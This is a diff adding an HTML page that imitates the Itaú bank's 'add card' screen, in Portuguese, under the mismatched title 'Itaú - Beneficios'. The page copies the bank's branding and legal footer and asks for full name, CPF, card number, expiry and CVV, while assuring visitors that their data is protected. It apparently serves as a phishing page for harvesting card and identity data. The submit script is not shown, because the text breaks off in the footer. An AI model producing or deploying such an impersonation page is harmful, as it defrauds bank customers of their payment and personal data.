@@ -1,0 +1,1167 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Itaú - Beneficios</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Itau+Display:wght@400;700&family=Inter:wght@300;400;500;600;700&family=OCR+B+Std:wght@400&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --itau-orange: #EC7000;
+            --itau-orange-hover: #D66000;
+            --itau-orange-light: #FFF3E6;
+            --itau-orange-50: #FFF8F2;
+            --itau-blue: #003087;
+            --itau-blue-light: #E6EDF7;
+            --itau-blue-dark: #001A5C;
+            --surface-0: #FFFFFF;
+            --surface-50: #F8F8F8;
+            --surface-100: #F0F0F0;
+            --surface-200: #E0E0E0;
+            --surface-300: #C0C0C0;
+            --text-primary: #1A1A1A;
+            --text-secondary: #666666;
+            --text-tertiary: #999999;
+            --text-disabled: #B3B3B3;
+            --success: #008C4F;
+            --success-light: #E6F5ED;
+            --error: #D32F2F;
+            --error-light: #FDE8E8;
+            --warning: #F5A623;
+            --font-display: 'Itau Display', 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            --font-body: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            --font-mono: 'OCR B Std', 'Courier New', monospace;
+            --pedra-sm: 12px;
+            --pedra-md: 16px;
+            --pedra-lg: 24px;
+            --pedra-xl: 32px;
+            --pedra-full: 9999px;
+            --shadow-sm: 0 1px 2px rgba(0,0,0,0.04);
+            --shadow-md: 0 4px 12px rgba(0,0,0,0.08);
+            --shadow-lg: 0 8px 24px rgba(0,0,0,0.12);
+            --shadow-orange: 0 4px 16px rgba(236,112,0,0.20);
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: var(--font-body);
+            background: var(--surface-50);
+            color: var(--text-primary);
+            min-height: 100vh;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+        .header {
+            background: var(--surface-0);
+            border-bottom: 1px solid var(--surface-200);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+        .header-top-bar {
+            height: 3px;
+            background: linear-gradient(90deg, var(--itau-orange) 0%, #FF9500 100%);
+        }
+        .header-inner {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 24px;
+            height: 64px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .logo { display: flex; align-items: center; gap: 14px; }
+        .logo-pedra {
+            width: 40px;
+            height: 40px;
+            background: var(--itau-orange);
+            border-radius: var(--pedra-md);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            box-shadow: 0 2px 8px rgba(236,112,0,0.25);
+        }
+        .logo-pedra::after {
+            content: '';
+            position: absolute;
+            inset: 0;
+            border-radius: var(--pedra-md);
+            background: linear-gradient(135deg, rgba(255,255,255,0.2) 0%, transparent 50%);
+        }
+        .logo-pedra svg { width: 22px; height: 22px; fill: white; z-index: 1; }
+        .logo-text {
+            font-family: var(--font-display);
+            font-size: 22px;
+            font-weight: 700;
+            color: var(--itau-blue);
+            letter-spacing: -0.3px;
+        }
+        .header-nav { display: flex; align-items: center; gap: 8px; }
+        .nav-item {
+            padding: 8px 16px;
+            border-radius: var(--pedra-full);
+            font-size: 14px;
+            font-weight: 500;
+            color: var(--text-secondary);
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+        .nav-item:hover { background: var(--surface-100); color: var(--text-primary); }
+        .nav-item.active { background: var(--itau-orange-light); color: var(--itau-orange); font-weight: 600; }
+        .user-area { display: flex; align-items: center; gap: 12px; }
+        .user-avatar {
+            width: 36px;
+            height: 36px;
+            border-radius: var(--pedra-full);
+            background: linear-gradient(135deg, var(--itau-orange) 0%, #FF9500 100%);
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            border: 2px solid var(--surface-0);
+            box-shadow: 0 0 0 2px var(--itau-orange-light);
+        }
+        .user-avatar:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 0 3px var(--itau-orange-light);
+        }
+        .main { max-width: 680px; margin: 0 auto; padding: 40px 24px 80px; }
+        .breadcrumb {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 32px;
+            font-size: 13px;
+            color: var(--text-tertiary);
+        }
+        .breadcrumb a { color: var(--itau-orange); text-decoration: none; font-weight: 500; transition: color 0.2s; }
+        .breadcrumb a:hover { color: var(--itau-orange-hover); text-decoration: underline; }
+        .breadcrumb-separator { color: var(--surface-300); }
+        .page-header { margin-bottom: 32px; }
+        .page-header h1 {
+            font-family: var(--font-display);
+            font-size: 28px;
+            font-weight: 700;
+            color: var(--text-primary);
+            margin-bottom: 8px;
+            letter-spacing: -0.5px;
+            line-height: 1.2;
+        }
+        .page-header p { font-size: 15px; color: var(--text-secondary); line-height: 1.5; }
+        .card-preview-section { margin-bottom: 32px; }
+        .card-preview-container { perspective: 1200px; max-width: 380px; margin: 0 auto; }
+        .credit-card {
+            width: 100%;
+            aspect-ratio: 1.586;
+            background: linear-gradient(145deg, #1A1A2E 0%, #16213E 50%, #0F3460 100%);
+            border-radius: var(--pedra-lg);
+            padding: 28px;
+            color: white;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.25), 0 0 0 1px rgba(255,255,255,0.05) inset;
+            transition: transform 0.4s cubic-bezier(0.34, 1.56, 0.64, 1);
+        }
+        .credit-card:hover { transform: translateY(-4px) rotateX(2deg); }
+        .credit-card::before {
+            content: '';
+            position: absolute;
+            top: -60%;
+            right: -40%;
+            width: 180%;
+            height: 180%;
+            background: radial-gradient(ellipse at center, rgba(255,255,255,0.06) 0%, transparent 60%);
+            transform: rotate(-15deg);
+            pointer-events: none;
+        }
+        .credit-card::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, var(--itau-orange) 0%, #FF9500 100%);
+            border-radius: 0 0 var(--pedra-lg) var(--pedra-lg);
+        }
+        .card-chip {
+            width: 48px;
+            height: 36px;
+            background: linear-gradient(135deg, #D4AF37 0%, #C5A028 25%, #E8C84A 50%, #B8960C 75%, #D4AF37 100%);
+            border-radius: 6px;
+            margin-bottom: 28px;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.3), inset 0 1px 0 rgba(255,255,255,0.3);
+            border: 1px solid rgba(180, 140, 20, 0.5);
+        }
+        .card-chip::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 2px;
+            right: 2px;
+            height: 1px;
+            background: rgba(0,0,0,0.25);
+            transform: translateY(-50%);
+            box-shadow: 0 -8px 0 rgba(0,0,0,0.15), 0 8px 0 rgba(0,0,0,0.15);
+        }
+        .card-chip::after {
+            content: '';
+            position: absolute;
+            left: 50%;
+            top: 2px;
+            bottom: 2px;
+            width: 1px;
+            background: rgba(0,0,0,0.25);
+            transform: translateX(-50%);
+        }
+        .chip-circuits { position: absolute; inset: 0; }
+        .chip-circuits::before, .chip-circuits::after {
+            content: '';
+            position: absolute;
+            border: 1px solid rgba(0,0,0,0.15);
+            border-radius: 50%;
+        }
+        .chip-circuits::before { width: 20px; height: 20px; top: 50%; left: 50%; transform: translate(-50%, -50%); }
+        .chip-circuits::after { width: 12px; height: 12px; top: 50%; left: 50%; transform: translate(-50%, -50%); background: rgba(0,0,0,0.08); }
+        .card-number {
+            font-family: var(--font-mono);
+            font-size: 22px;
+            letter-spacing: 3px;
+            margin-bottom: 24px;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.3);
+            color: rgba(255,255,255,0.95);
+            line-height: 1;
+        }
+        .card-details { display: flex; justify-content: space-between; align-items: flex-end; }
+        .card-holder-section { flex: 1; }
+        .card-label { font-size: 9px; text-transform: uppercase; letter-spacing: 1.5px; opacity: 0.5; margin-bottom: 4px; font-weight: 500; }
+        .card-holder-name {
+            font-size: 13px;
+            text-transform: uppercase;
+            letter-spacing: 1.2px;
+            opacity: 0.85;
+            font-weight: 500;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+            max-width: 200px;
+        }
+        .card-expiry-section { text-align: right; margin-right: 16px; }
+        .card-expiry-value { font-family: var(--font-mono); font-size: 15px; letter-spacing: 1px; opacity: 0.9; }
+        .card-brand { position: absolute; bottom: 28px; right: 28px; display: flex; align-items: center; gap: 4px; }
+        .card-brand-logo { font-family: var(--font-display); font-size: 20px; font-weight: 700; font-style: italic; letter-spacing: 1px; opacity: 0.9; }
+        .visa-logo { display: flex; align-items: center; }
+        .visa-logo .v { font-family: var(--font-display); font-size: 22px; font-weight: 800; font-style: italic; color: white; letter-spacing: -1px; }
+        .visa-logo .i { font-family: var(--font-display); font-size: 22px; font-weight: 800; font-style: italic; color: #1A1F71; background: white; padding: 0 2px; border-radius: 2px; margin: 0 1px; letter-spacing: -1px; }
+        .visa-logo .s { font-family: var(--font-display); font-size: 22px; font-weight: 800; font-style: italic; color: white; letter-spacing: -1px; }
+        .visa-logo .a { font-family: var(--font-display); font-size: 22px; font-weight: 800; font-style: italic; color: white; letter-spacing: -1px; }
+        .mastercard-logo { display: flex; align-items: center; }
+        .mastercard-circle { width: 22px; height: 22px; border-radius: 50%; opacity: 0.9; }
+        .mastercard-circle.red { background: #EB001B; margin-right: -8px; }
+        .mastercard-circle.orange { background: #F79E1B; }
+        .amex-logo {
+            width: 40px;
+            height: 26px;
+            background: white;
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-family: var(--font-display);
+            font-size: 10px;
+            font-weight: 800;
+            color: #016FD0;
+            letter-spacing: 0.5px;
+        }
+        .form-card {
+            background: var(--surface-0);
+            border-radius: var(--pedra-lg);
+            padding: 32px;
+            box-shadow: var(--shadow-md);
+            border: 1px solid var(--surface-200);
+        }
+        .form-card + .form-card { margin-top: 16px; }
+        .section-title {
+            font-family: var(--font-display);
+            font-size: 18px;
+            font-weight: 700;
+            color: var(--text-primary);
+            margin-bottom: 24px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .section-title-icon {
+            width: 32px;
+            height: 32px;
+            background: var(--itau-orange-light);
+            border-radius: var(--pedra-sm);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--itau-orange);
+        }
+        .card-types { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; margin-bottom: 24px; }
+        .card-type-option {
+            position: relative;
+            padding: 16px 12px;
+            border: 2px solid var(--surface-200);
+            border-radius: var(--pedra-md);
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.25s cubic-bezier(0.34, 1.56, 0.64, 1);
+            background: var(--surface-0);
+        }
+        .card-type-option:hover { border-color: var(--itau-orange); transform: translateY(-2px); box-shadow: var(--shadow-sm); }
+        .card-type-option.selected { border-color: var(--itau-orange); background: var(--itau-orange-50); box-shadow: var(--shadow-orange); }
+        .card-type-option.selected::after {
+            content: '';
+            position: absolute;
+            top: 8px;
+            right: 8px;
+            width: 18px;
+            height: 18px;
+            background: var(--itau-orange);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .card-type-option.selected::before {
+            content: '✓';
+            position: absolute;
+            top: 8px;
+            right: 8px;
+            width: 18px;
+            height: 18px;
+            color: white;
+            font-size: 10px;
+            font-weight: 700;
+            z-index: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .card-type-icon { height: 32px; display: flex; align-items: center; justify-content: center; margin-bottom: 8px; }
+        .card-type-label { font-size: 13px; font-weight: 600; color: var(--text-primary); }
+        .card-type-option.selected .card-type-label { color: var(--itau-orange); }
+        .form-group { margin-bottom: 20px; }
+        .form-label { display: block; margin-bottom: 6px; font-size: 13px; font-weight: 600; color: var(--text-primary); letter-spacing: -0.2px; }
+        .form-label .optional { font-weight: 400; color: var(--text-tertiary); }
+        .form-input-wrapper { position: relative; }
+        .form-input {
+            width: 100%;
+            padding: 13px 16px;
+            border: 1.5px solid var(--surface-200);
+            border-radius: var(--pedra-md);
+            font-size: 15px;
+            font-family: var(--font-body);
+            color: var(--text-primary);
+            background: var(--surface-0);
+            transition: all 0.2s ease;
+            outline: none;
+        }
+        .form-input::placeholder { color: var(--text-disabled); font-weight: 400; }
+        .form-input:focus { border-color: var(--itau-orange); box-shadow: 0 0 0 3px rgba(236,112,0,0.12); }
+        .form-input.valid { border-color: var(--success); background: var(--success-light); }
+        .form-input.invalid { border-color: var(--error); background: var(--error-light); }
+        .form-input-icon { position: absolute; right: 14px; top: 50%; transform: translateY(-50%); color: var(--text-tertiary); pointer-events: none; }
+        .form-row { display: grid; grid-template-columns: 2fr 1fr 1fr; gap: 16px; }
+        .form-row-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+        .error-message { font-size: 12px; color: var(--error); margin-top: 6px; display: none; align-items: center; gap: 4px; }
+        .error-message.show { display: flex; }
+        .error-message::before {
+            content: '!';
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            width: 14px;
+            height: 14px;
+            background: var(--error);
+            color: white;
+            border-radius: 50%;
+            font-size: 9px;
+            font-weight: 700;
+        }
+        .security-info {
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+            padding: 16px;
+            background: var(--itau-blue-light);
+            border-radius: var(--pedra-md);
+            margin: 24px 0;
+            border: 1px solid rgba(0,48,135,0.08);
+        }
+        .security-icon {
+            width: 36px;
+            height: 36px;
+            background: var(--itau-blue);
+            border-radius: var(--pedra-sm);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            flex-shrink: 0;
+        }
+        .security-text h4 { font-size: 13px; font-weight: 600; color: var(--itau-blue); margin-bottom: 2px; }
+        .security-text p { font-size: 12px; color: var(--text-secondary); line-height: 1.5; }
+        .btn-group { display: flex; gap: 12px; margin-top: 24px; }
+        .btn {
+            padding: 14px 28px;
+            border: none;
+            border-radius: var(--pedra-full);
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            font-family: var(--font-body);
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            outline: none;
+            position: relative;
+            overflow: hidden;
+        }
+        .btn-primary {
+            background: var(--itau-orange);
+            color: white;
+            box-shadow: var(--shadow-orange);
+            flex: 1;
+        }
+        .btn-primary:hover { background: var(--itau-orange-hover); transform: translateY(-1px); box-shadow: 0 6px 20px rgba(236,112,0,0.30); }
+        .btn-primary:active { transform: translateY(0); }
+        .btn-secondary {
+            background: var(--surface-0);
+            color: var(--text-primary);
+            border: 1.5px solid var(--surface-200);
+            padding: 14px 24px;
+        }
+        .btn-secondary:hover { border-color: var(--itau-orange); color: var(--itau-orange); background: var(--itau-orange-50); }
+        .cards-list-section { margin-top: 32px; }
+        .cards-list-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; }
+        .cards-list-header h3 { font-family: var(--font-display); font-size: 18px; font-weight: 700; color: var(--text-primary); }
+        .cards-count { font-size: 13px; color: var(--text-tertiary); font-weight: 500; }
+        .added-card-item {
+            background: var(--surface-0);
+            border-radius: var(--pedra-md);
+            padding: 20px;
+            margin-bottom: 12px;
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            border: 1.5px solid var(--surface-200);
+            transition: all 0.25s ease;
+            cursor: pointer;
+        }
+        .added-card-item:hover { border-color: var(--itau-orange); box-shadow: var(--shadow-md); transform: translateX(4px); }
+        .added-card-brand {
+            width: 48px;
+            height: 32px;
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 11px;
+            font-weight: 700;
+            flex-shrink: 0;
+        }
+        .added-card-brand.visa { background: linear-gradient(135deg, #1A1F71 0%, #2D3A8C 100%); color: white; font-style: italic; }
+        .added-card-brand.mastercard { background: linear-gradient(135deg, #EB001B 0%, #F79E1B 100%); color: white; }
+        .added-card-brand.amex { background: linear-gradient(135deg, #016FD0 0%, #007BC1 100%); color: white; }
+        .added-card-info { flex: 1; min-width: 0; }
+        .added-card-nickname { font-size: 14px; font-weight: 600; color: var(--text-primary); margin-bottom: 2px; }
+        .added-card-number { font-family: var(--font-mono); font-size: 13px; color: var(--text-secondary); letter-spacing: 1px; }
+        .added-card-status {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            padding: 6px 12px;
+            background: var(--success-light);
+            color: var(--success);
+            border-radius: var(--pedra-full);
+            font-size: 12px;
+            font-weight: 600;
+            flex-shrink: 0;
+        }
+        .status-dot { width: 6px; height: 6px; background: var(--success); border-radius: 50%; }
+        .delete-btn {
+            background: none;
+            border: none;
+            color: var(--text-tertiary);
+            cursor: pointer;
+            padding: 8px;
+            border-radius: var(--pedra-sm);
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .delete-btn:hover { background: var(--error-light); color: var(--error); }
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.45);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(6px);
+            padding: 24px;
+        }
+        .modal-overlay.active { display: flex; }
+        .modal {
+            background: var(--surface-0);
+            border-radius: var(--pedra-xl);
+            padding: 40px;
+            max-width: 420px;
+            width: 100%;
+            text-align: center;
+            box-shadow: var(--shadow-lg);
+            animation: modalIn 0.35s cubic-bezier(0.34, 1.56, 0.64, 1);
+        }
+        @keyframes modalIn {
+            from { opacity: 0; transform: scale(0.92) translateY(16px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+        .modal-icon {
+            width: 72px;
+            height: 72px;
+            background: var(--success);
+            border-radius: var(--pedra-full);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            color: white;
+            font-size: 32px;
+            box-shadow: 0 8px 24px rgba(0,140,79,0.25);
+        }
+        .modal h2 { font-family: var(--font-display); font-size: 22px; font-weight: 700; color: var(--text-primary); margin-bottom: 8px; }
+        .modal p { font-size: 14px; color: var(--text-secondary); margin-bottom: 28px; line-height: 1.6; }
+        .footer { background: var(--surface-0); border-top: 1px solid var(--surface-200); margin-top: 48px; }
+        .footer-inner { max-width: 1200px; margin: 0 auto; padding: 40px 24px; }
+        .footer-top { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 32px; flex-wrap: wrap; gap: 24px; }
+        .footer-brand { display: flex; align-items: center; gap: 10px; }
+        .footer-brand .logo-pedra { width: 32px; height: 32px; border-radius: var(--pedra-sm); }
+        .footer-brand .logo-pedra svg { width: 18px; height: 18px; }
+        .footer-brand-text { font-family: var(--font-display); font-size: 16px; font-weight: 700; color: var(--itau-blue); }
+        .footer-links { display: flex; gap: 24px; flex-wrap: wrap; }
+        .footer-links a { font-size: 13px; color: var(--text-secondary); text-decoration: none; transition: color 0.2s; }
+        .footer-links a:hover { color: var(--itau-orange); }
+        .footer-divider { height: 1px; background: var(--surface-200); margin-bottom: 24px; }
+        .footer-legal { font-size: 11px; line-height: 1.8; color: var(--text-tertiary); }
+        .footer-legal p { margin-bottom: 4px; }
+        .footer-legal strong { color: var(--text-secondary); font-weight: 600; }
+        .footer-bottom { margin-top: 20px; padding-top: 20px; border-top: 1px solid var(--surface-200); display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: 12px; }
+        .footer-copyright { font-size: 12px; color: var(--text-tertiary); }
+        .footer-badges { display: flex; gap: 12px; align-items: center; }
+        .footer-badge { font-size: 11px; color: var(--text-tertiary); display: flex; align-items: center; gap: 4px; }
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(12px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .animate-in { animation: fadeInUp 0.4s ease-out forwards; }
+        .delay-1 { animation-delay: 0.05s; opacity: 0; }
+        .delay-2 { animation-delay: 0.1s; opacity: 0; }
+        .delay-3 { animation-delay: 0.15s; opacity: 0; }
+        @media (max-width: 640px) {
+            .header-inner { padding: 0 16px; height: 56px; }
+            .nav-item { display: none; }
+            .main { padding: 24px 16px 60px; }
+            .page-header h1 { font-size: 24px; }
+            .form-card { padding: 24px 20px; }
+            .form-row { grid-template-columns: 1fr; }
+            .form-row-2 { grid-template-columns: 1fr; }
+            .card-types { grid-template-columns: 1fr; }
+            .credit-card { padding: 20px; }
+            .card-number { font-size: 18px; letter-spacing: 2px; }
+            .btn-group { flex-direction: column; }
+            .footer-top { flex-direction: column; }
+            .footer-bottom { flex-direction: column; text-align: center; }
+        }
+    </style>
+</head>
+<body>
+    <header class="header">
+        <div class="header-top-bar"></div>
+        <div class="header-inner">
+            <div class="logo">
+                <div class="logo-pedra">
+                    <span style="color: white; font-family: var(--font-display); font-size: 11px; font-weight: 700; z-index: 1;">Itaú</span>
+                </div>
+                <span class="logo-text">itaú</span>
+            </div>
+            <nav class="header-nav">
+                <div class="nav-item">Início</div>
+                <div class="nav-item">Conta</div>
+                <div class="nav-item active">Cartões</div>
+                <div class="nav-item">Serviços</div>
+            </nav>
+            <div class="user-area">
+                <div class="user-avatar">JD</div>
+            </div>
+        </div>
+    </header>
+
+    <main class="main">
+        <nav class="breadcrumb animate-in">
+            <a href="#">Início</a>
+            <span class="breadcrumb-separator">/</span>
+            <a href="#">Cartões</a>
+            <span class="breadcrumb-separator">/</span>
+            <span style="color: var(--text-primary); font-weight: 500;">Adicionar Cartão</span>
+        </nav>
+
+        <div class="page-header animate-in delay-1">
+            <h1>Adicionar Cartão</h1>
+            <p>Cadastre um novo cartão de crédito ou débito para usar em suas compras e pagamentos.</p>
+        </div>
+
+        <div class="card-preview-section animate-in delay-2">
+            <div class="card-preview-container">
+                <div class="credit-card" id="cardPreview">
+                    <div class="card-chip"><div class="chip-circuits"></div></div>
+                    <div class="card-number" id="previewNumber">#### #### #### ####</div>
+                    <div class="card-details">
+                        <div class="card-holder-section">
+                            <div class="card-label">Titular do Cartão</div>
+                            <div class="card-holder-name" id="previewHolder">NOME NO CARTÃO</div>
+                        </div>
+                        <div class="card-expiry-section">
+                            <div class="card-label">Validade</div>
+                            <div class="card-expiry-value" id="previewExpiry">MM/AA</div>
+                        </div>
+                        <div class="card-brand" id="cardBrand">
+                            <div class="visa-logo" id="visaLogo">
+                                <span class="v">V</span><span class="i">I</span><span class="s">S</span><span class="a">A</span>
+                            </div>
+                            <div class="mastercard-logo" id="mastercardLogo" style="display:none;">
+                                <div class="mastercard-circle red"></div>
+                                <div class="mastercard-circle orange"></div>
+                            </div>
+                            <div class="amex-logo" id="amexLogo" style="display:none;">AMEX</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Dados Pessoais -->
+        <div class="form-card animate-in delay-2">
+            <div class="section-title">
+                <div class="section-title-icon">
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg>
+                </div>
+                Dados Pessoais
+            </div>
+            <form id="personalForm">
+                <div class="form-row-2">
+                    <div class="form-group">
+                        <label class="form-label">Nome Completo</label>
+                        <input type="text" class="form-input" id="fullName" placeholder="Digite seu nome completo" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">CPF</label>
+                        <div class="form-input-wrapper">
+                            <input type="text" class="form-input" id="cpf" placeholder="000.000.000-00" maxlength="14" oninput="formatCPF(this); validateCPF(this)" required>
+                        </div>
+                        <div class="error-message" id="cpfError">CPF inválido. Verifique os dígitos.</div>
+                    </div>
+                </div>
+            </form>
+        </div>
+
+        <!-- Dados do Cartão -->
+        <div class="form-card animate-in delay-3">
+            <div class="section-title">
+                <div class="section-title-icon">
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                        <rect x="1" y="4" width="22" height="16" rx="2" ry="2"></rect>
+                        <line x1="1" y1="10" x2="23" y2="10"></line>
+                    </svg>
+                </div>
+                Dados do Cartão
+            </div>
+
+            <div class="card-types">
+                <div class="card-type-option selected" data-type="visa" onclick="selectCardType(this)">
+                    <div class="card-type-icon">
+                        <svg width="40" height="26" viewBox="0 0 40 26" fill="none">
+                            <rect width="40" height="26" rx="4" fill="#1A1F71"/>
+                            <text x="20" y="17" text-anchor="middle" fill="white" font-family="Arial" font-size="11" font-weight="bold" font-style="italic">VISA</text>
+                        </svg>
+                    </div>
+                    <div class="card-type-label">Visa</div>
+                </div>
+                <div class="card-type-option" data-type="mastercard" onclick="selectCardType(this)">
+                    <div class="card-type-icon">
+                        <svg width="40" height="26" viewBox="0 0 40 26" fill="none">
+                            <circle cx="14" cy="13" r="10" fill="#EB001B" opacity="0.9"/>
+                            <circle cx="26" cy="13" r="10" fill="#F79E1B" opacity="0.9"/>
+                        </svg>
+                    </div>
+                    <div class="card-type-label">Mastercard</div>
+                </div>
+                <div class="card-type-option" data-type="amex" onclick="selectCardType(this)">
+                    <div class="card-type-icon">
+                        <svg width="40" height="26" viewBox="0 0 40 26" fill="none">
+                            <rect width="40" height="26" rx="4" fill="#016FD0"/>
+                            <text x="20" y="16" text-anchor="middle" fill="white" font-family="Arial" font-size="8" font-weight="bold">AMEX</text>
+                        </svg>
+                    </div>
+                    <div class="card-type-label">American Express</div>
+                </div>
+            </div>
+
+            <form id="cardForm" onsubmit="handleSubmit(event)">
+                <div class="form-group">
+                    <label class="form-label">Número do Cartão</label>
+                    <div class="form-input-wrapper">
+                        <input type="text" class="form-input" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" oninput="formatCardNumber(this); updatePreview(); validateNumber(this)" required>
+                        <span class="form-input-icon">
+                            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                                <rect x="1" y="4" width="22" height="16" rx="2" ry="2"></rect>
+                                <line x1="1" y1="10" x2="23" y2="10"></line>
+                            </svg>
+                        </span>
+                    </div>
+                    <div class="error-message" id="numberError">Número do cartão inválido. Verifique os dígitos.</div>
+                </div>
+
+                <div class="form-group">
+                    <label class="form-label">Nome do Titular</label>
+                    <input type="text" class="form-input" id="cardHolder" placeholder="Como aparece no cartão" oninput="updatePreview()" required>
+                </div>
+
+                <div class="form-row">
+                    <div class="form-group">
+                        <label class="form-label">Validade</label>
+                        <input type="text" class="form-input" id="expiryDate" placeholder="MM/AA" maxlength="5" oninput="formatExpiry(this); updatePreview()" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">CVV</label>
+                        <input type="text" class="form-input" id="cvv" placeholder="123" maxlength="4" oninput="this.value = this.value.replace(/\D/g, '')" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Apelido <span class="optional">(opcional)</span></label>
+                        <input type="text" class="form-input" id="cardNickname" placeholder="Ex: Cartão Pessoal">
+                    </div>
+                </div>
+
+                <div class="security-info">
+                    <div class="security-icon">
+                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                            <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
+                        </svg>
+                    </div>
+                    <div class="security-text">
+                        <h4>Seus dados estão protegidos</h4>
+                        <p>Utilizamos criptografia de 256 bits e estamos em conformidade com os mais rigorosos padrões de segurança do mercado financeiro.</p>
+                    </div>
+                </div>
+
+                <div class="btn-group">
+                    <button type="button" class="btn btn-secondary" onclick="clearForm()">Limpar</button>
+                    <button type="submit" class="btn btn-primary">
+                        Adicionar Cartão
+                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+                            <line x1="5" y1="12" x2="19" y2="12"></line>
+                            <polyline points="12 5 19 12 12 19"></polyline>
+                        </svg>
+                    </button>
+                </div>
+            </form>
+        </div>
+
+        <div class="cards-list-section" id="cardsListSection" style="display: none;">
+            <div class="cards-list-header">
+                <h3>Cartões Cadastrados</h3>
+                <span class="cards-count" id="cardsCount">0 cartões</span>
+            </div>
+            <div id="cardsContainer"></div>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="footer-inner">
+            <div class="footer-top">
+                <div class="footer-brand">
+                    <div class="logo-pedra">
+                        <span style="color: white; font-family: var(--font-display); font-size: 9px; font-weight: 700; z-index: 1;">Itaú</span>
+                    </div>
+                    <span class="footer-brand-text">itaú</span>
+                </div>
+                <div class="footer-links">
+                    <a href="#">Política de Privacidade</a>
+                    <a href="#">Termos de Uso</a>
+                    <a href="#">Segurança</a>
+                    <a href="#">Ouvidoria</a>
+                    <a href="#">Acessibilidade</a>
+                </div>
+            </div>
+            <div class="footer-divider"></div>
+            <div class="footer-legal">
+                <p><strong>© 2026 Itaú Unibanco Holding S.A.</strong> CNPJ: 60.872.504/0001-23</p>
+                <p>Praça Alfredo Egydio de Souza Aranha, 100, Torre Olavo Setubal, Parque Jabaquara - CEP 04344-902 - São Paulo - Brasil.</p>
+                <p>O Itaú Unibanco Holding S.A. é integrante do Conglomerado Itaú Unibanco e possui autorização do Banco Central do Brasil para operar como banco múltiplo e realizar operações nos termos da legislação vigente.</p>
+            </div>
+            <div class="footer-bottom">
+                <span class="footer-copyright">Todos os direitos reservados.</span>
+                <div class="footer-badges">
+                    <span class="footer-badge">
